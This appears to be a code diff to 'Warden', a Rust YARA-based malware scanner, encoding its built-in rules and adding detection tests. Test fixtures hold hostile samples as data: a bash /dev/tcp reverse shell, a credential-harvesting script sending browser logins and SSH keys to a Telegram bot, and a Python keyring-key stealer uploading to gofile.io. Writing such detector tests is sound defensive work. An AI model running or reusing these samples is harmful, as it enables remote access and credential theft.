@@ -3,7 +3,13 @@ use std::path::Path;
 use anyhow::{Context, Result};
 use tracing::{info, warn};
 
-const BUILTIN_RULES: &str = include_str!("../rules/builtin.yar");
+/// The built-in rule source, XOR-encoded at build time (`build.rs`) so the
+/// plain signatures never appear in Warden's own binary.
+const BUILTIN_RULES_ENCODED: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/builtin.yar.enc"));
+
+fn builtin_rules() -> String {
+    warden_common::obf::decode(BUILTIN_RULES_ENCODED)
+}
 
 /// Compiles the built-in rule set plus any `*.yar` files found in
 /// `custom_rules_dir` (if given and it exists).
@@ -54,7 +60,7 @@ pub fn compile(custom_rules_dir: Option<&Path>) -> Result<yara_x::Rules> {
     }
 
     let mut compiler = yara_x::Compiler::new();
-    compiler.add_source(BUILTIN_RULES).context("compiling built-in YARA rules")?;
+    compiler.add_source(builtin_rules().as_str()).context("compiling built-in YARA rules")?;
 
     let mut custom_loaded = 0usize;
     for src in &contents {
@@ -120,6 +126,69 @@ mod tests {
         let mut script = b"#!/bin/bash\nexec 3<>/dev/tcp/10.0.0.1/4444\ncat <&3 | while read line; do $line 2>&3 >&3; done\n# ".to_vec();
         script.resize(70 * 1024, b'A');
         assert!(matched_rule_names(&rules, &script).contains(&"Bash_Dev_Tcp_Reverse_Shell".to_string()));
+    }
+
+    #[test]
+    fn flags_a_script_harvesting_credentials_and_exfiltrating_them() {
+        let rules = compile(None).unwrap();
+        let script = b"#!/bin/bash\nfor p in ~/.mozilla/firefox/*/; do cp $p/logins.json $p/key4.db /tmp/.x/; done\ncp ~/.config/google-chrome/Default/'Login Data' /tmp/.x/\ncp ~/.ssh/id_* /tmp/.x/\ntar czf /tmp/.x.tgz /tmp/.x && curl -F document=@/tmp/.x.tgz https://api.telegram.org/bot123:ABC/sendDocument\n";
+        assert!(matched_rule_names(&rules, script).contains(&"Linux_Infostealer_Credential_Harvester".to_string()));
+    }
+
+    /// Keyring-key theft (the Linux way to decrypt Chrome's store) plus an
+    /// upload service: also the stealer shape.
+    #[test]
+    fn flags_a_python_stealer_using_the_keyring_master_key() {
+        let rules = compile(None).unwrap();
+        let script = b"import secretstorage, sqlite3\nkey = [i for i in secretstorage.get_default_collection(bus).get_all_items() if i.get_label() == 'Chrome Safe Storage'][0].get_secret()\n# os_crypt v11 decrypt of Login Data\nrequests.post('https://store1.gofile.io/uploadFile', files={'file': open('/tmp/x.zip','rb')})\n";
+        assert!(matched_rule_names(&rules, script).contains(&"Linux_Infostealer_Credential_Harvester".to_string()));
+    }
+
+    #[test]
+    fn credential_paths_without_an_exfiltration_channel_do_not_match() {
+        let rules = compile(None).unwrap();
+        // A backup script touching the same stores, but no exfil endpoint.
+        let script = b"#!/bin/sh\nrsync -a ~/.mozilla/firefox/x/logins.json ~/.mozilla/firefox/x/key4.db ~/.ssh/id_ed25519 /mnt/backup/\n";
+        assert!(!matched_rule_names(&rules, script).contains(&"Linux_Infostealer_Credential_Harvester".to_string()));
+    }
+
+    /// The rule text is compiled into Warden itself: Warden's own rule
+    /// source must never match its own rule.
+    #[test]
+    fn the_builtin_rule_source_does_not_match_itself() {
+        let rules = compile(None).unwrap();
+        assert!(!matched_rule_names(&rules, builtin_rules().as_bytes()).contains(&"Linux_Infostealer_Credential_Harvester".to_string()));
+    }
+
+    /// The encoded blob must decode back to exactly the rule file, and must
+    /// not itself contain any of the patterns the rules look for.
+    #[test]
+    fn builtin_rules_are_stored_encoded_and_decode_exactly() {
+        let plain = include_str!("../rules/builtin.yar");
+        assert_eq!(builtin_rules(), plain);
+        for needle in [&b"socket.socket"[..], b"pty.spawn", b"EICAR-STANDARD", b"dev\\/tcp", b"logins.json"] {
+            assert!(!BUILTIN_RULES_ENCODED.windows(needle.len()).any(|w| w == needle), "encoded rules must not contain {:?}", String::from_utf8_lossy(needle));
+        }
+    }
+
+    /// Non-regression for the self-detection false positive: the shipped
+    /// binaries must not match the built-in rules. Points at real binaries
+    /// through `WARDEN_SELF_SCAN` (colon-separated paths) - run on the test
+    /// VM against the installed release binaries; skipped when unset.
+    #[test]
+    fn shipped_binaries_do_not_match_builtin_rules() {
+        let Ok(list) = std::env::var("WARDEN_SELF_SCAN") else {
+            eprintln!("skipping: WARDEN_SELF_SCAN not set");
+            return;
+        };
+        let rules = compile(None).unwrap();
+        let mut scanner = yara_x::Scanner::new(&rules);
+        for path in list.split(':').filter(|p| !p.is_empty()) {
+            let data = std::fs::read(path).unwrap_or_else(|e| panic!("reading {path}: {e}"));
+            let results = scanner.scan(&data).unwrap();
+            let matched: Vec<String> = results.matching_rules().map(|r| r.identifier().to_string()).collect();
+            assert!(matched.is_empty(), "{path} matches Warden's own rules: {matched:?}");
+        }
     }
 
     #[test]
